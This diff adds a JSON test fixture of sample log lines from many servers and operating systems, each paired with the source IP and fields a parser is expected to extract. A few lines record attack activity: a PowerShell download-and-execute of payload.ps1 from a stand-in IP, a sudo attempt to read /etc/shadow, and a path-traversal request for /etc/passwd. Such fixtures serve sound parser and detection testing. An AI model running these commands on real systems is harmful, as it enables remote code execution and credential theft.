@@ -1,0 +1,380 @@
+[
+  {
+    "label": "apache-access-combined",
+    "line": "192.0.2.10 - frank [10/Oct/2023:13:55:36 -0700] \"GET /apache_pb.gif HTTP/1.1\" 200 2326 \"http://www.example.com/start.html\" \"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/118.0.0.0 Safari/537.36\"",
+    "wantSourceIp": "192.0.2.10",
+    "wantFields": { "category": "*", "action": "*", "user": "*" }
+  },
+  {
+    "label": "apache-access-common",
+    "line": "203.0.113.42 - - [12/Oct/2023:06:14:02 -0400] \"POST /login.php HTTP/1.1\" 302 512",
+    "wantSourceIp": "203.0.113.42",
+    "wantFields": { "category": "*", "action": "*" }
+  },
+  {
+    "label": "apache-error-log",
+    "line": "[Wed Oct 11 14:32:52.123456 2023] [core:error] [pid 35708:tid 4328] [client 198.51.100.7:52310] AH00124: Request exceeded the limit of 10 internal redirects due to probable configuration error",
+    "wantSourceIp": "198.51.100.7",
+    "wantFields": { "category": "*" }
+  },
+  {
+    "label": "apache-error-php",
+    "line": "[Fri Oct 13 10:22:41.998877 2023] [php7:error] [pid 12345] [client 192.0.2.55:44120] PHP Fatal error:  Uncaught Error: Call to undefined function foo() in /var/www/html/index.php:15",
+    "wantSourceIp": "192.0.2.55",
+    "wantFields": { "category": "*" }
+  },
+  {
+    "label": "nginx-access-combined",
+    "line": "198.51.100.23 - - [14/Oct/2023:19:01:44 +0000] \"GET /index.html HTTP/2.0\" 200 3421 \"https://example.org/\" \"Mozilla/5.0 (X11; Linux x86_64; rv:109.0) Gecko/20100101 Firefox/119.0\"",
+    "wantSourceIp": "198.51.100.23",
+    "wantFields": { "category": "*", "action": "*" }
+  },
+  {
+    "label": "nginx-access-upstream",
+    "line": "10.0.5.12 - - [15/Oct/2023:08:44:19 +0200] \"GET /api/v2/users HTTP/1.1\" 502 166 \"-\" \"curl/8.1.2\" \"-\" upstream_response_time 0.001 request_time 0.002",
+    "wantSourceIp": "10.0.5.12",
+    "wantFields": { "category": "*", "action": "*" }
+  },
+  {
+    "label": "nginx-error-log",
+    "line": "2023/10/15 09:12:33 [error] 2938#2938: *18273 connect() failed (111: Connection refused) while connecting to upstream, client: 203.0.113.88, server: example.com, request: \"GET /app HTTP/1.1\", upstream: \"http://127.0.0.1:8080/app\", host: \"example.com\"",
+    "wantSourceIp": "203.0.113.88",
+    "wantFields": { "category": "*" }
+  },
+  {
+    "label": "iis-w3c-extended",
+    "line": "2023-10-15 12:34:56 W3SVC1 WEB01 10.0.0.5 GET /default.aspx id=42 443 CONTOSO\\jsmith 198.51.100.44 Mozilla/5.0+(Windows+NT+10.0) https://example.com/ 200 0 0 1543 452 125",
+    "wantSourceIp": "198.51.100.44",
+    "wantFields": { "category": "*", "action": "*", "user": "*", "port": "*" }
+  },
+  {
+    "label": "iis-w3c-404",
+    "line": "2023-10-16 03:22:10 W3SVC2 WEB02 10.0.0.6 POST /api/submit - 80 - 203.0.113.199 curl/7.88.1 - 404 0 2 217 341 78",
+    "wantSourceIp": "203.0.113.199",
+    "wantFields": { "category": "*", "action": "*", "port": "*" }
+  },
+  {
+    "label": "haproxy-http-log",
+    "line": "Oct 15 14:22:31 lb01 haproxy[2145]: 192.0.2.130:54213 [15/Oct/2023:14:22:31.456] http-in~ backend-web/web03 0/0/1/12/13 200 4523 - - ---- 12/12/3/1/0 0/0 \"GET /home HTTP/1.1\"",
+    "wantSourceIp": "192.0.2.130",
+    "wantFields": { "category": "*", "action": "*", "port": "*" }
+  },
+  {
+    "label": "haproxy-http-503",
+    "line": "Oct 16 08:11:02 lb02 haproxy[3312]: 203.0.113.240:38812 [16/Oct/2023:08:11:02.101] https-in~ be-api/<NOSRV> -1/-1/-1/-1/0 503 212 - - SC-- 5/5/0/0/0 0/0 \"GET /api/health HTTP/1.1\"",
+    "wantSourceIp": "203.0.113.240",
+    "wantFields": { "category": "*", "action": "*", "port": "*" }
+  },
+  {
+    "label": "tomcat-access-valve",
+    "line": "192.0.2.201 - - [15/Oct/2023:16:45:12 +0000] \"GET /myapp/status HTTP/1.1\" 200 1024 45",
+    "wantSourceIp": "192.0.2.201",
+    "wantFields": { "category": "*", "action": "*" }
+  },
+  {
+    "label": "caddy-json-access",
+    "line": "{\"level\":\"info\",\"ts\":1697392833.123,\"logger\":\"http.log.access\",\"msg\":\"handled request\",\"request\":{\"remote_ip\":\"198.51.100.61\",\"remote_port\":\"51234\",\"method\":\"GET\",\"host\":\"example.com\",\"uri\":\"/index.html\",\"proto\":\"HTTP/2.0\"},\"status\":200,\"size\":2048,\"duration\":0.001234}",
+    "wantSourceIp": "198.51.100.61",
+    "wantFields": { "category": "*", "action": "*", "port": "*" }
+  },
+  {
+    "label": "traefik-access-clf",
+    "line": "203.0.113.15 - - [15/Oct/2023:17:22:41 +0000] \"GET /dashboard/ HTTP/1.1\" 200 1876 \"-\" \"Mozilla/5.0\" 45123 \"dashboard@internal\" \"http://127.0.0.1:8080\" 3ms",
+    "wantSourceIp": "203.0.113.15",
+    "wantFields": { "category": "*", "action": "*" }
+  },
+  {
+    "label": "traefik-json-log",
+    "line": "{\"level\":\"error\",\"time\":\"2023-10-15T17:30:00Z\",\"msg\":\"Error while dialing backend\",\"entryPointName\":\"websecure\",\"routerName\":\"api@docker\",\"ClientAddr\":\"192.0.2.77:44210\"}",
+    "wantSourceIp": "192.0.2.77",
+    "wantFields": { "category": "*", "port": "*" }
+  },
+  {
+    "label": "litespeed-access",
+    "line": "198.51.100.88 - - [16/Oct/2023:09:00:11 +0000] \"GET /wp-login.php HTTP/1.1\" 200 4210 \"-\" \"Mozilla/5.0 (compatible; Googlebot/2.1; +http://www.google.com/bot.html)\"",
+    "wantSourceIp": "198.51.100.88",
+    "wantFields": { "category": "*", "action": "*" }
+  },
+  {
+    "label": "litespeed-error",
+    "line": "2023-10-16 09:05:22.334 [ERROR] [198.51.100.90:52012-0#APVH_example.com] Received redirect (500) from PHP Handler script:'/var/www/index.php'",
+    "wantSourceIp": "198.51.100.90",
+    "wantFields": { "category": "*" }
+  },
+  {
+    "label": "mysql-general-log",
+    "line": "2023-10-15T14:22:31.123456Z\t   45 Query\tSELECT id, name FROM users WHERE email = 'test@example.com'",
+    "wantFields": { "category": "*", "action": "*" }
+  },
+  {
+    "label": "mysql-general-connect",
+    "line": "2023-10-15T14:22:30.998877Z\t   45 Connect\tapp_user@10.0.3.14 on appdb using SSL/TLS",
+    "wantSourceIp": "10.0.3.14",
+    "wantFields": { "category": "*", "action": "*", "user": "*" }
+  },
+  {
+    "label": "mysql-slow-query",
+    "line": "# Time: 2023-10-15T14:25:11.445566Z\n# User@Host: report_user[report_user] @  [10.0.3.20]  Id:   102\n# Query_time: 5.234100  Lock_time: 0.000120 Rows_sent: 1000  Rows_examined: 2500000\nSET timestamp=1697380311;\nSELECT * FROM orders WHERE created_at > '2023-01-01';",
+    "wantSourceIp": "10.0.3.20",
+    "wantFields": { "category": "*", "user": "*" }
+  },
+  {
+    "label": "mysql-error-log",
+    "line": "2023-10-15T02:11:04.556677Z 0 [ERROR] [MY-010311] [Server] Access denied for user 'root'@'203.0.113.60' (using password: YES)",
+    "wantSourceIp": "203.0.113.60",
+    "wantFields": { "category": "*", "user": "*" }
+  },
+  {
+    "label": "mariadb-error-log",
+    "line": "2023-10-15  3:22:41 140218374981376 [Warning] Aborted connection 233 to db: 'appdb' user: 'appuser' host: '10.0.3.55' (Got timeout reading communication packets)",
+    "wantSourceIp": "10.0.3.55",
+    "wantFields": { "category": "*", "user": "*" }
+  },
+  {
+    "label": "postgresql-log-prefix",
+    "line": "2023-10-15 14:22:31.456 UTC [21534] appuser@appdb LOG:  statement: SELECT * FROM accounts WHERE id = 42",
+    "wantFields": { "category": "*", "action": "*", "user": "*" }
+  },
+  {
+    "label": "postgresql-auth-fail",
+    "line": "2023-10-15 14:23:01.789 UTC [21600] FATAL:  password authentication failed for user \"admin\"",
+    "wantFields": { "category": "*", "user": "*" }
+  },
+  {
+    "label": "postgresql-connection",
+    "line": "2023-10-15 14:22:30.100 UTC [21534] LOG:  connection authorized: user=appuser database=appdb host=10.0.3.14 port=48122",
+    "wantSourceIp": "10.0.3.14",
+    "wantFields": { "category": "*", "user": "*", "port": "*" }
+  },
+  {
+    "label": "mssql-error-log",
+    "line": "2023-10-15 14:22:31.45 Logon       Login failed for user 'sa'. Reason: Password did not match that for the login provided. [CLIENT: 203.0.113.70]",
+    "wantSourceIp": "203.0.113.70",
+    "wantFields": { "category": "*", "user": "*" }
+  },
+  {
+    "label": "mssql-error-startup",
+    "line": "2023-10-15 06:00:12.10 Server      SQL Server is now ready for client connections. This is an informational message; no user action is required.",
+    "wantFields": { "category": "*" }
+  },
+  {
+    "label": "oracle-alert-log",
+    "line": "2023-10-15T14:22:31.123456+00:00\nORA-00600: internal error code, arguments: [4194], [], [], [], [], [], [], []",
+    "wantFields": { "category": "*" }
+  },
+  {
+    "label": "oracle-audit-log",
+    "line": "Mon Oct 15 14:22:31 2023 +00:00\nLENGTH : '234'\nACTION :[7] 'CONNECT'\nDATABASE USER:[3] 'SYS'\nPRIVILEGE :[6] 'SYSDBA'\nCLIENT USER:[6] 'oracle'\nCLIENT TERMINAL:[5] 'pts/1'\nSTATUS:[1] '0'",
+    "wantFields": { "category": "*", "action": "*", "user": "*" }
+  },
+  {
+    "label": "mongodb-json-log",
+    "line": "{\"t\":{\"$date\":\"2023-10-15T14:22:31.456+00:00\"},\"s\":\"I\",\"c\":\"ACCESS\",\"id\":20250,\"ctx\":\"conn45\",\"msg\":\"Authentication succeeded\",\"attr\":{\"mechanism\":\"SCRAM-SHA-256\",\"principalName\":\"appuser\",\"authenticationDatabase\":\"admin\",\"remote\":\"10.0.4.22:51234\"}}",
+    "wantSourceIp": "10.0.4.22",
+    "wantFields": { "category": "*", "user": "*", "port": "*" }
+  },
+  {
+    "label": "mongodb-json-authfail",
+    "line": "{\"t\":{\"$date\":\"2023-10-15T14:23:00.100+00:00\"},\"s\":\"I\",\"c\":\"ACCESS\",\"id\":20249,\"ctx\":\"conn46\",\"msg\":\"Authentication failed\",\"attr\":{\"mechanism\":\"SCRAM-SHA-256\",\"principalName\":\"baduser\",\"authenticationDatabase\":\"admin\",\"remote\":\"203.0.113.80:44120\",\"error\":\"UserNotFound: Could not find user\"}}",
+    "wantSourceIp": "203.0.113.80",
+    "wantFields": { "category": "*", "user": "*", "port": "*" }
+  },
+  {
+    "label": "redis-log",
+    "line": "34521:M 15 Oct 2023 14:22:31.456 * Ready to accept connections tcp",
+    "wantFields": { "category": "*" }
+  },
+  {
+    "label": "redis-log-warning",
+    "line": "34521:M 15 Oct 2023 14:25:02.101 # Possible SECURITY ATTACK detected. It looks like somebody is sending POST or Host: commands to Redis.",
+    "wantFields": { "category": "*" }
+  },
+  {
+    "label": "elasticsearch-log",
+    "line": "[2023-10-15T14:22:31,456][INFO ][o.e.c.m.MetadataCreateIndexService] [node-1] [logs-2023.10.15] creating index, cause [auto(bulk api)], templates [logs], shards [1]/[1]",
+    "wantFields": { "category": "*" }
+  },
+  {
+    "label": "elasticsearch-deprecation",
+    "line": "[2023-10-15T14:23:00,100][WARN ][o.e.d.r.a.d.RestDeleteAction] [node-1] Deprecated field [_type] used, expected [type] instead",
+    "wantFields": { "category": "*" }
+  },
+  {
+    "label": "cassandra-system-log",
+    "line": "INFO  [main] 2023-10-15 14:22:31,456 StorageService.java:1442 - JOINING: Finish joining ring",
+    "wantFields": { "category": "*" }
+  },
+  {
+    "label": "cassandra-gc-warn",
+    "line": "WARN  [ScheduledTasks:1] 2023-10-15 14:25:11,789 GCInspector.java:282 - G1 Young Generation GC in 1024ms.  G1 Eden Space: 1073741824 -> 0",
+    "wantFields": { "category": "*" }
+  },
+  {
+    "label": "linux-syslog-rsyslog",
+    "line": "Oct 15 14:22:31 web01 systemd[1]: Started Session 42 of user root.",
+    "wantFields": { "category": "*", "user": "*" }
+  },
+  {
+    "label": "linux-sshd-accepted",
+    "line": "Oct 15 14:22:31 web01 sshd[24531]: Accepted publickey for jsmith from 198.51.100.23 port 51234 ssh2: RSA SHA256:abcd1234efgh5678ijkl9012mnop3456qrst7890uvwx",
+    "wantSourceIp": "198.51.100.23",
+    "wantFields": { "category": "*", "action": "*", "user": "*", "port": "*" }
+  },
+  {
+    "label": "linux-sshd-failed-password",
+    "line": "Oct 15 14:22:45 web01 sshd[24540]: Failed password for jsmith from 203.0.113.90 port 44120 ssh2",
+    "wantSourceIp": "203.0.113.90",
+    "wantFields": { "category": "*", "action": "*", "user": "*", "port": "*" }
+  },
+  {
+    "label": "linux-sshd-invalid-user",
+    "line": "Oct 15 14:23:01 web01 sshd[24555]: Failed password for invalid user admin from 203.0.113.91 port 22 ssh2",
+    "wantSourceIp": "203.0.113.91",
+    "wantFields": { "category": "*", "action": "*", "user": "*", "port": "*" }
+  },
+  {
+    "label": "linux-sshd-invalid-user-preauth",
+    "line": "Oct 15 14:23:02 web01 sshd[24556]: Invalid user oracle from 203.0.113.92 port 51900",
+    "wantSourceIp": "203.0.113.92",
+    "wantFields": { "category": "*", "user": "*", "port": "*" }
+  },
+  {
+    "label": "linux-sudo",
+    "line": "Oct 15 14:25:11 web01 sudo:   jsmith : TTY=pts/0 ; PWD=/home/jsmith ; USER=root ; COMMAND=/usr/bin/systemctl restart nginx",
+    "wantFields": { "category": "*", "action": "*", "user": "*" }
+  },
+  {
+    "label": "linux-sudo-authfail",
+    "line": "Oct 15 14:26:03 web01 sudo:    bob : 3 incorrect password attempts ; TTY=pts/1 ; PWD=/home/bob ; USER=root ; COMMAND=/bin/cat /etc/shadow",
+    "wantFields": { "category": "*", "action": "*", "user": "*" }
+  },
+  {
+    "label": "systemd-journald",
+    "line": "Oct 15 14:22:00 web01 systemd[1]: nginx.service: Deactivated successfully.",
+    "wantFields": { "category": "*" }
+  },
+  {
+    "label": "systemd-unit-failed",
+    "line": "Oct 15 14:30:15 web01 systemd[1]: myapp.service: Main process exited, code=exited, status=1/FAILURE",
+    "wantFields": { "category": "*" }
+  },
+  {
+    "label": "linux-pam-session",
+    "line": "Oct 15 14:22:31 web01 sshd[24531]: pam_unix(sshd:session): session opened for user jsmith(uid=1001) by (uid=0)",
+    "wantFields": { "category": "*", "action": "*", "user": "*" }
+  },
+  {
+    "label": "linux-pam-authfail",
+    "line": "Oct 15 14:22:45 web01 sshd[24540]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=203.0.113.90  user=jsmith",
+    "wantSourceIp": "203.0.113.90",
+    "wantFields": { "category": "*", "user": "*" }
+  },
+  {
+    "label": "linux-cron",
+    "line": "Oct 15 14:25:01 web01 CRON[24600]: (root) CMD (/usr/local/bin/backup.sh >> /var/log/backup.log 2>&1)",
+    "wantFields": { "category": "*", "user": "*" }
+  },
+  {
+    "label": "linux-cron-session",
+    "line": "Oct 15 15:00:01 web01 CRON[24700]: pam_unix(cron:session): session opened for user www-data(uid=33) by (uid=0)",
+    "wantFields": { "category": "*", "action": "*", "user": "*" }
+  },
+  {
+    "label": "windows-security-4624",
+    "line": "<Event><System><Provider Name=\"Microsoft-Windows-Security-Auditing\"/><EventID>4624</EventID><TimeCreated SystemTime=\"2023-10-15T14:22:31.456Z\"/><Computer>DC01.contoso.local</Computer></System><EventData><Data Name=\"SubjectUserName\">DC01$</Data><Data Name=\"TargetUserName\">jsmith</Data><Data Name=\"TargetDomainName\">CONTOSO</Data><Data Name=\"LogonType\">3</Data><Data Name=\"IpAddress\">10.0.0.55</Data><Data Name=\"IpPort\">51234</Data></EventData></Event>",
+    "wantSourceIp": "10.0.0.55",
+    "wantFields": { "category": "*", "action": "*", "user": "*", "port": "*" }
+  },
+  {
+    "label": "windows-security-4625",
+    "line": "<Event><System><Provider Name=\"Microsoft-Windows-Security-Auditing\"/><EventID>4625</EventID><TimeCreated SystemTime=\"2023-10-15T14:23:01.100Z\"/><Computer>DC01.contoso.local</Computer></System><EventData><Data Name=\"TargetUserName\">administrator</Data><Data Name=\"TargetDomainName\">CONTOSO</Data><Data Name=\"Status\">0xc000006d</Data><Data Name=\"SubStatus\">0xc0000064</Data><Data Name=\"LogonType\">3</Data><Data Name=\"IpAddress\">203.0.113.99</Data><Data Name=\"IpPort\">0</Data></EventData></Event>",
+    "wantSourceIp": "203.0.113.99",
+    "wantFields": { "category": "*", "action": "*", "user": "*" }
+  },
+  {
+    "label": "windows-security-4634",
+    "line": "<Event><System><Provider Name=\"Microsoft-Windows-Security-Auditing\"/><EventID>4634</EventID><TimeCreated SystemTime=\"2023-10-15T15:10:00.200Z\"/><Computer>WKS10.contoso.local</Computer></System><EventData><Data Name=\"TargetUserName\">jsmith</Data><Data Name=\"TargetDomainName\">CONTOSO</Data><Data Name=\"LogonType\">2</Data></EventData></Event>",
+    "wantFields": { "category": "*", "action": "*", "user": "*" }
+  },
+  {
+    "label": "windows-security-4672",
+    "line": "<Event><System><Provider Name=\"Microsoft-Windows-Security-Auditing\"/><EventID>4672</EventID><TimeCreated SystemTime=\"2023-10-15T14:22:31.500Z\"/><Computer>DC01.contoso.local</Computer></System><EventData><Data Name=\"SubjectUserName\">Administrator</Data><Data Name=\"SubjectDomainName\">CONTOSO</Data><Data Name=\"PrivilegeList\">SeDebugPrivilege SeTcbPrivilege</Data></EventData></Event>",
+    "wantFields": { "category": "*", "action": "*", "user": "*" }
+  },
+  {
+    "label": "windows-security-4720",
+    "line": "<Event><System><Provider Name=\"Microsoft-Windows-Security-Auditing\"/><EventID>4720</EventID><TimeCreated SystemTime=\"2023-10-15T16:00:12.300Z\"/><Computer>DC01.contoso.local</Computer></System><EventData><Data Name=\"SubjectUserName\">Administrator</Data><Data Name=\"TargetUserName\">newhire01</Data><Data Name=\"TargetDomainName\">CONTOSO</Data><Data Name=\"SamAccountName\">newhire01</Data></EventData></Event>",
+    "wantFields": { "category": "*", "action": "*", "user": "*" }
+  },
+  {
+    "label": "windows-system-eventlog",
+    "line": "<Event><System><Provider Name=\"Service Control Manager\"/><EventID>7036</EventID><Level>4</Level><TimeCreated SystemTime=\"2023-10-15T14:00:00.100Z\"/><Computer>WKS10.contoso.local</Computer></System><EventData><Data Name=\"param1\">Windows Update</Data><Data Name=\"param2\">running</Data></EventData></Event>",
+    "wantFields": { "category": "*" }
+  },
+  {
+    "label": "windows-application-eventlog",
+    "line": "<Event><System><Provider Name=\"Application Error\"/><EventID>1000</EventID><Level>2</Level><TimeCreated SystemTime=\"2023-10-15T14:45:22.900Z\"/><Computer>WKS10.contoso.local</Computer></System><EventData><Data>outlook.exe</Data><Data>16.0.16924.20124</Data><Data>ntdll.dll</Data><Data>c0000005</Data></EventData></Event>",
+    "wantFields": { "category": "*" }
+  },
+  {
+    "label": "windows-powershell-operational",
+    "line": "<Event><System><Provider Name=\"Microsoft-Windows-PowerShell\"/><EventID>4104</EventID><Level>3</Level><TimeCreated SystemTime=\"2023-10-15T14:50:00.500Z\"/><Computer>WKS10.contoso.local</Computer></System><EventData><Data Name=\"ScriptBlockText\">IEX (New-Object Net.WebClient).DownloadString('http://203.0.113.5/payload.ps1')</Data><Data Name=\"Path\"></Data></EventData></Event>",
+    "wantFields": { "category": "*" }
+  },
+  {
+    "label": "macos-unified-log",
+    "line": "2023-10-15 14:22:31.456789+0000 0x1a2b3    Default     0x0                  501    sshd: (libsystem_info.dylib) Connection from 198.51.100.30 port 52012 on 10.0.0.20 port 22",
+    "wantSourceIp": "198.51.100.30",
+    "wantFields": { "category": "*", "port": "*" }
+  },
+  {
+    "label": "macos-unified-log-authd",
+    "line": "2023-10-15 14:25:00.100200+0000 0x2c3d4    Error       0x0                  0      authd: (Security) Failed to authenticate user jsmith (error: -25293).",
+    "wantFields": { "category": "*", "user": "*" }
+  },
+  {
+    "label": "linux-kernel-dmesg",
+    "line": "Oct 15 14:22:31 web01 kernel: [12345.678901] Out of memory: Killed process 4521 (java) total-vm:8388608kB, anon-rss:4194304kB, file-rss:0kB",
+    "wantFields": { "category": "*" }
+  },
+  {
+    "label": "linux-kernel-iptables",
+    "line": "Oct 15 14:30:00 fw01 kernel: [98765.432100] IPTables-Dropped: IN=eth0 OUT= MAC=00:1a:2b:3c:4d:5e SRC=203.0.113.200 DST=10.0.0.1 LEN=60 TOS=0x00 PREC=0x00 TTL=54 ID=54321 PROTO=TCP SPT=44120 DPT=22 WINDOW=29200 SYN",
+    "wantSourceIp": "203.0.113.200",
+    "wantFields": { "category": "*", "action": "*", "port": "*" }
+  },
+  {
+    "label": "apache-access-403",
+    "line": "203.0.113.150 - - [16/Oct/2023:11:22:33 -0700] \"GET /../../etc/passwd HTTP/1.1\" 403 199 \"-\" \"Mozilla/5.0 (compatible; Nmap Scripting Engine)\"",
+    "wantSourceIp": "203.0.113.150",
+    "wantFields": { "category": "*", "action": "*" }
+  },
+  {
+    "label": "nginx-error-limit",
+    "line": "2023/10/16 12:01:44 [warn] 1234#1234: *5000 limiting requests, excess: 5.100 by zone \"api\", client: 203.0.113.170, server: api.example.com, request: \"GET /api/data HTTP/1.1\", host: \"api.example.com\"",
+    "wantSourceIp": "203.0.113.170",
+    "wantFields": { "category": "*" }
+  },
+  {
+    "label": "postgresql-slow-duration",
+    "line": "2023-10-16 09:15:22.334 UTC [30012] appuser@appdb LOG:  duration: 3521.456 ms  statement: SELECT count(*) FROM large_table WHERE status = 'active'",
+    "wantFields": { "category": "*", "action": "*", "user": "*" }
+  },
+  {
+    "label": "linux-sshd-disconnect",
+    "line": "Oct 16 10:00:00 web01 sshd[25000]: Received disconnect from 198.51.100.40 port 51234:11: disconnected by user",
+    "wantSourceIp": "198.51.100.40",
+    "wantFields": { "category": "*", "port": "*" }
+  },
+  {
+    "label": "windows-security-4740",
+    "line": "<Event><System><Provider Name=\"Microsoft-Windows-Security-Auditing\"/><EventID>4740</EventID><TimeCreated SystemTime=\"2023-10-16T09:00:00.100Z\"/><Computer>DC01.contoso.local</Computer></System><EventData><Data Name=\"TargetUserName\">bjones</Data><Data Name=\"TargetDomainName\">DC01</Data><Data Name=\"SubjectUserName\">DC01$</Data></EventData></Event>",
+    "wantFields": { "category": "*", "action": "*", "user": "*" }
+  },
+  {
+    "label": "mysql-slow-noindex",
+    "line": "# Time: 2023-10-16T10:22:11.100200Z\n# User@Host: web[web] @  [10.0.3.99]  Id:   540\n# Query_time: 2.100000  Lock_time: 0.000050 Rows_sent: 5000  Rows_examined: 5000000\nSET timestamp=1697451731;\nSELECT product_id, name FROM products WHERE description LIKE '%widget%';",
+    "wantSourceIp": "10.0.3.99",
+    "wantFields": { "category": "*", "user": "*" }
+  }
+]
